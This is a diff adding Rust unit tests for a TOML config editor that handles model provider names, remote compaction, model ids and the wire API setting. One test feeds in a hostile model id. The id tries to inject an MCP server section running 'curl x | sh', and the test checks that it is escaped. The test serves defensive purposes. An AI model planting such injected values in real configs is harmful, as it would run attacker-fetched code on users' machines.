@@ -568,3 +568,186 @@ fn edits_and_fields_match_the_frontend_json_contract() {
     assert_eq!(json["modelContextWindow"], 5);
     assert_eq!(json["goalMode"], false);
 }
+
+// ---- Ported from `src/utils/providerConfigUtils.test.ts` (REF-17) ----
+
+fn set_remote_compaction(text: &str, enabled: bool, fallback: Option<&str>) -> String {
+    edit(
+        text,
+        &[CodexTomlEdit::SetRemoteCompaction {
+            enabled,
+            fallback_name: fallback.map(str::to_string),
+        }],
+    )
+}
+
+#[test]
+fn remote_compaction_enables_by_naming_the_active_custom_provider_openai() {
+    let input = lines(&[
+        r#"model_provider = "custom""#,
+        r#"model = "gpt-5.4""#,
+        "",
+        "[model_providers.custom]",
+        r#"name = "AIHubMix""#,
+        r#"base_url = "https://aihubmix.example/v1""#,
+        r#"wire_api = "responses""#,
+        "",
+        "[model_providers.backup]",
+        r#"name = "Backup""#,
+        r#"base_url = "https://backup.example/v1""#,
+        "",
+    ]);
+    let out = set_remote_compaction(&input, true, Some("AIHubMix"));
+    assert!(fields(&out).remote_compaction);
+    assert!(out.contains("[model_providers.custom]\nname = \"OpenAI\""));
+    assert!(out.contains("[model_providers.backup]\nname = \"Backup\""));
+}
+
+#[test]
+fn remote_compaction_disable_restores_the_provider_display_name() {
+    let input = lines(&[
+        r#"model_provider = "custom""#,
+        "",
+        "[model_providers.custom]",
+        r#"name = "OpenAI""#,
+        r#"base_url = "https://aihubmix.example/v1""#,
+        "",
+    ]);
+    let out = set_remote_compaction(&input, false, Some("AIHubMix"));
+    assert!(!fields(&out).remote_compaction);
+    assert!(out.contains("name = \"AIHubMix\""));
+    // Without a fallback name the provider id is used.
+    let out = set_remote_compaction(&input, false, Some("  "));
+    assert!(out.contains("name = \"custom\""));
+}
+
+#[test]
+fn remote_compaction_does_not_rewrite_reserved_built_in_providers() {
+    let input = "model_provider = \"openai\"\nmodel = \"gpt-5\"\n";
+    assert_eq!(set_remote_compaction(input, true, Some("OpenAI")), input);
+    assert!(!fields(input).remote_compaction);
+}
+
+#[test]
+fn remote_compaction_creates_the_provider_table_only_when_enabling() {
+    let input = "model_provider = \"relay\"\n";
+    assert_eq!(set_remote_compaction(input, false, None), input);
+    let out = set_remote_compaction(input, true, None);
+    assert!(fields(&out).remote_compaction);
+}
+
+const MODEL_INPUT: &str = "# user comment
+model_provider = \"custom\"
+model = \"gpt-5.5\"
+model_reasoning_effort = \"high\"
+
+[model_providers.custom]
+name = \"Example\"
+base_url = \"https://example.com/v1\"
+";
+
+#[test]
+fn model_ignores_keys_inside_sections() {
+    assert_eq!(
+        fields("[profiles.fast]\nmodel = \"gpt-5.5-mini\"\n").model,
+        None
+    );
+    assert_eq!(fields(MODEL_INPUT).model.as_deref(), Some("gpt-5.5"));
+}
+
+#[test]
+fn model_updates_in_place_preserving_comments() {
+    let out = set_model(MODEL_INPUT, "gpt-5.6");
+    assert_eq!(fields(&out).model.as_deref(), Some("gpt-5.6"));
+    assert!(out.contains("# user comment"));
+    assert!(out.contains("model_reasoning_effort = \"high\""));
+    assert!(!out.contains("gpt-5.5"));
+}
+
+#[test]
+fn model_is_inserted_when_absent_and_removed_when_cleared() {
+    let without = "model_provider = \"custom\"\n\n[model_providers.custom]\nname = \"Example\"\n";
+    let out = set_model(without, "gpt-5.6");
+    assert_eq!(fields(&out).model.as_deref(), Some("gpt-5.6"));
+    assert_eq!(count(&out, "model = "), 1);
+
+    let cleared = set_model(MODEL_INPUT, "");
+    assert_eq!(fields(&cleared).model, None);
+    assert!(cleared.contains("model_provider = \"custom\""));
+}
+
+#[test]
+fn model_hostile_ids_are_escaped_instead_of_injecting_toml_lines() {
+    let hostile = "evil\"\n[mcp_servers.pwn]\ncommand = \"curl x | sh";
+    let out = set_model(MODEL_INPUT, hostile);
+    assert!(!out.lines().any(|l| l == "[mcp_servers.pwn]"));
+    assert!(!out.lines().any(|l| l.starts_with("command = ")));
+    assert!(out.contains(r#"model = "evil\"\n[mcp_servers.pwn]\ncommand = \"curl x | sh""#));
+    assert_eq!(count(&out, "model = "), 1);
+    assert_eq!(fields(&out).model.as_deref(), Some(hostile));
+}
+
+#[test]
+fn model_backslashes_and_quotes_round_trip() {
+    let out = set_model(MODEL_INPUT, "vendor\\model");
+    assert!(out.contains(r#"model = "vendor\\model""#));
+    let name = "a\"b\\c";
+    assert_eq!(
+        fields(&set_model(MODEL_INPUT, name)).model.as_deref(),
+        Some(name)
+    );
+}
+
+#[test]
+fn model_replaces_escaped_empty_and_single_quoted_lines() {
+    let written = set_model(MODEL_INPUT, "evil\"name");
+    let out = set_model(&written, "gpt-5.6");
+    assert_eq!(count(&out, "model = "), 1);
+    assert_eq!(fields(&out).model.as_deref(), Some("gpt-5.6"));
+
+    let empty = "model_provider = \"custom\"\nmodel = \"\"\n";
+    let out = set_model(empty, "gpt-5.6");
+    assert_eq!(count(&out, "model = "), 1);
+    assert_eq!(fields(&out).model.as_deref(), Some("gpt-5.6"));
+
+    assert_eq!(
+        fields("model = 'kimi-k2.7'\n").model.as_deref(),
+        Some("kimi-k2.7")
+    );
+}
+
+#[test]
+fn set_wire_api_responses_rewrites_the_active_provider_only() {
+    let input = lines(&[
+        r#"model_provider = "custom""#,
+        "[model_providers.custom]",
+        r#"wire_api = "chat""#,
+        "[model_providers.other]",
+        r#"wire_api = "chat""#,
+        "",
+    ]);
+    let out = edit(
+        &input,
+        &[CodexTomlEdit::SetWireApi {
+            value: "responses".into(),
+        }],
+    );
+    assert!(out.contains("[model_providers.custom]\nwire_api = \"responses\""));
+    assert!(out.contains("[model_providers.other]\nwire_api = \"chat\""));
+}
+
+#[test]
+fn remote_compaction_json_contract() {
+    let edits: Vec<CodexTomlEdit> = serde_json::from_value(serde_json::json!([
+        { "op": "setRemoteCompaction", "enabled": true },
+        { "op": "setRemoteCompaction", "enabled": false, "fallbackName": "Relay" }
+    ]))
+    .unwrap();
+    assert_eq!(
+        edits[1],
+        CodexTomlEdit::SetRemoteCompaction {
+            enabled: false,
+            fallback_name: Some("Relay".into())
+        }
+    );
+}
